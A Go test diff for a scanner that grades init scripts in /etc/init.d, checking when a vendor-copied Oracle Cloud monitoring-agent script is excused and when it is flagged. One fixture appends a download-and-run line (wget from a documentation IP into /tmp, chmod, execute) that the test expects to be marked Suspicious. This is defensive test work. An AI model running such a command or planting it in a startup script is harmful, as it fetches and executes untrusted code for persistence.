@@ -241,3 +241,61 @@ func TestScanBudget(t *testing.T) {
 		t.Errorf("title %q", f.Title)
 	}
 }
+
+const (
+	umaInit     = "/etc/init.d/unified-monitoring-agent"
+	umaTemplate = "/opt/unified-monitoring-agent/etc/init.d/unified-monitoring-agent"
+)
+
+// Oracle Cloud's unified-monitoring-agent postinst copies its init script
+// from the package's own files to /etc/init.d, so no package lists it
+// there. It is Info only while it is an exact copy of the unchanged
+// packaged template and the package is installed.
+func TestVendorCopiedInitScript(t *testing.T) {
+	uma := read(t, "unified-monitoring-agent")
+	cases := []struct {
+		name    string
+		owned   bool
+		tmplMD5 string
+		copy    string
+		mode    os.FileMode
+		want    check.Severity
+	}{
+		{"exact copy, package installed", true, "", uma, 0o755, check.Info},
+		{"package not installed", false, "", uma, 0o755, check.Review},
+		{"template changed after install", true, md5hex("other"), uma, 0o755, check.Review},
+		{"copy with an extra command", true, "", uma + "/usr/local/lib/upd &\n", 0o755, check.Review},
+		{"copy with a malicious line", true, "", uma + "wget -q http://203.0.113.9/x -O /tmp/x; chmod +x /tmp/x; /tmp/x &\n", 0o755, check.Suspicious},
+		{"group-writable copy", true, "", uma, 0o775, check.Review},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			fs := debianFS(t)
+			fs.File(umaTemplate, uma, 0o755)
+			if tc.owned {
+				fs.Owned(umaTemplate, "unified-monitoring-agent", tc.tmplMD5)
+			}
+			fs.File(umaInit, tc.copy, tc.mode)
+			got := checktest.Run(t, Check{}, fs.Context())
+			f := checktest.Want(t, got, tc.want, umaInit)
+			isVendor := f.Evidence["vendor"] != ""
+			if isVendor != (tc.want == check.Info) {
+				t.Errorf("evidence %v", f.Evidence)
+			}
+			if isVendor && (f.Evidence["package"] != "unified-monitoring-agent" || f.Evidence["copy_of"] != umaTemplate) {
+				t.Errorf("evidence %v", f.Evidence)
+			}
+		})
+	}
+}
+
+// Another init script with the vendor's content is not excused: the rule
+// is per exact path.
+func TestVendorInitScriptExactPath(t *testing.T) {
+	uma := read(t, "unified-monitoring-agent")
+	fs := debianFS(t)
+	fs.File(umaTemplate, uma, 0o755).Owned(umaTemplate, "unified-monitoring-agent", "")
+	fs.File("/etc/init.d/unified-monitoring-agentd", uma, 0o755)
+	got := checktest.Run(t, Check{}, fs.Context())
+	checktest.Want(t, got, check.Review, "/etc/init.d/unified-monitoring-agentd")
+}
